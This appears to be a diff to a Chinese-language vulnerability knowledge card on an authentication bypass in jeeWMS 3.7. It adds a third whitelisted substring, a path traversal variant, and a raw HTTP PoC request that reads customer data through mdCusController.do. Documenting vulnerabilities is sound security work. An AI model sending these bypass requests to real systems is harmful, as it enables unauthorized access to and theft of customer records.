@@ -11,6 +11,7 @@ aliases:
 - rest 白名单绕过
 - excludeContainUrls 绕过
 - wmsApiController.do 绕过
+- wmOmNoticeHController.do 绕过
 tags:
 - jeewms
 - java
@@ -26,10 +27,11 @@ confidence: high
 status: verified
 affected_versions: jeeWMS 3.7（原文复现 commit 580e924afed5a...）
 created: '2026-11-05'
-updated: '2026-11-05'
+updated: '2026-12-10'
 verification:
   verified_by: verifier-V39
   verified_at: '2026-11-05T06:27:59+08:00'
+  additional_notes: 2026-12-10 依文章 17299 补录：excludeContainUrls 第三条白名单串 wmOmNoticeHController.do 及 mdCusController.do?datagrid 数据读取 PoC；该文仅多暴露此白名单串与实例，不构成独立手法，由本卡吸收。
   notes: 已对照原文与43张图核对：web.xml 两 DispatcherServlet（图02）、AuthInterceptor preHandle 正则 ^rest/[a-zA-Z0-9_/]+$ 放行 + excludeUrls.contains + moHuContain 子串（图03/04）、ResourceUtil.getRequestPath 保留 ? 仅截断 &（图05）；?wmsApiController.do 参数拼接与白名单段 ../ 穿越示例与原文一致。未验证点：未本机复现，原文未给逐条 403/200 对比；原文明确漏洞存在版本 3.7，affected_versions 保留；frontmatter 无 sources/source_url。
 ---
 
@@ -54,8 +56,8 @@ jeeWMS 的 `AuthInterceptor.preHandle()` 用三条宽松规则放行请求：`re
   if (excludeUrls.contains(requestPath)) return true;
   else if (moHuContain(excludeContainUrls, requestPath)) return true;
   ```
-  `moHuContain` 是 `key.contains(str)`：只要 `requestPath` 中包含 `wmsApiController.do` 或 `systemController/showOrDownByurl.do` 任一子串就放行。于是 `/jeewms/cgUploadController.do?wmsApiController.do` 被当作包含白名单串而放行。
-- 还可用路径穿越：`/jeewms/wmsApiController.do/../cgUploadController.do`、`/jeewms/systemController/showOrDownByurl.do/../../cgUploadController.do`。原始 URI 含白名单子串，容器规范化后落到目标控制器。
+  `moHuContain` 是 `key.contains(str)`：只要 `requestPath` 中包含白名单子串就放行。调试可见 `excludeContainUrls` 至少含三条：`wmsApiController.do`、`systemController/showOrDownByurl.do`、`wmOmNoticeHController.do`，任选其一即可。于是 `/jeewms/cgUploadController.do?wmsApiController.do` 被当作包含白名单串而放行。
+- 还可用路径穿越：`/jeewms/wmsApiController.do/../cgUploadController.do`、`/jeewms/systemController/showOrDownByurl.do/../../cgUploadController.do`、`/jeewms/wmOmNoticeHController.do/../mdCusController.do`。原始 URI 含白名单子串，容器规范化后落到目标控制器（如 mdCusController.do?datagrid 直接拖客户敏感数据）。
 - 对 `/rest/*` 的请求，因为 `?` 会被正则排除，所以攻击者必须把参数放在请求体中（`application/x-www-form-urlencoded` 或 multipart），不能放在 query string。
 
 ## 触发条件
@@ -100,6 +102,12 @@ Host: target:8081
 ```http
 GET /jeewms/systemController/showOrDownByurl.do/../../cgUploadController.do HTTP/1.1
 Host: target:8081
+```
+
+```http
+POST /jeewms/wmOmNoticeHController.do/../mdCusController.do?datagrid&field=id,createName,keHuBianMa HTTP/1.1
+Host: target:8081
+Content-Length: 0
 ```
 
 ## 变体与关联
